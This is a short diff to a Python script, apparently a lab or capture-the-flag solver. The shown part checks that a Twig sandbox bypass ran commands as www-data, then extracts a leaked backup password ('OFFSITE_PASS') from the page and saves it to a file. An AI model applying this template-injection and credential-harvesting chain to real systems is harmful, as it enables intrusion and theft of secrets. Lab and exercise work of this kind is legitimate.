@@ -367,10 +367,13 @@ def main():
             assert twig_status == 200, f"Admin-created Twig page returned HTTP {twig_status}"
             assert "uid=33(www-data)" in twig_html, "Admin-created Twig sandbox bypass did not execute as www-data"
             decoded_twig_html = html.unescape(twig_html)
-            credential_line = next((line.strip() for line in decoded_twig_html.splitlines() if line.strip().startswith('# OFFSITE_PASS=')), '')
-            credential_parts = credential_line.split(chr(34))
-            assert len(credential_parts) == 3 and credential_parts[1], "Twig output did not expose the backup credential comment"
-            Path(MAX_PASSWORD_FILE).write_text(credential_parts[1] + chr(10), encoding="utf-8")
+            marker = 'OFFSITE_PASS=' + chr(34)
+            marker_start = decoded_twig_html.find(marker)
+            assert marker_start >= 0, "Twig output did not expose the backup credential comment"
+            password_start = marker_start + len(marker)
+            password_end = decoded_twig_html.find(chr(34), password_start)
+            assert password_end > password_start, "Twig output contained an empty backup credential"
+            Path(MAX_PASSWORD_FILE).write_text(decoded_twig_html[password_start:password_end] + chr(10), encoding="utf-8")
             os.chmod(MAX_PASSWORD_FILE, 0o600)
             print("PASS: Admin-created Twig page returned the Web Flag and backup credential")
 
